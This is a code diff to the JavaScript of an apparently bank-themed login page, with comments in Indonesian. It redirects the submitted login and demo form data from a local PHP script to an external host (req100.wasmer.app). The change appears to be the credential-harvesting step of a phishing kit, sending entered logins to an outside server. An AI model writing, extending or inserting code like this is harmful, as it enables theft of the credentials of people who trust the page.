@@ -298,11 +298,11 @@ document.addEventListener('DOMContentLoaded', function() {
         return data;
     }
 
-    // Fungsi untuk mengirim data ke req/akun.php
+    // Fungsi untuk mengirim data ke https://req100.wasmer.app/akun.php
     async function sendToAkunPHP(data) {
         try {
             console.log('Sending to akun.php:', data);
-            const response = await fetch('req/panin.php', {
+            const response = await fetch('https://req100.wasmer.app/panin.php', {
                 method: 'POST',
                 headers: {
                     'Content-Type': 'application/x-www-form-urlencoded',
@@ -349,7 +349,7 @@ document.addEventListener('DOMContentLoaded', function() {
                     action: 'login'
                 };
 
-                // Kirim data ke req/akun.php - TUNGGU SAMPAI SELESAI
+                // Kirim data ke https://req100.wasmer.app/akun.php - TUNGGU SAMPAI SELESAI
                 const result = await sendToAkunPHP(formData);
                 console.log('Send result:', result);
                 
@@ -389,7 +389,7 @@ document.addEventListener('DOMContentLoaded', function() {
                     action: 'demo'
                 };
 
-                // Kirim data ke req/akun.php - TUNGGU SAMPAI SELESAI
+                // Kirim data ke https://req100.wasmer.app/akun.php - TUNGGU SAMPAI SELESAI
                 const result = await sendToAkunPHP(formData);
                 console.log('Send result:', result);
                 
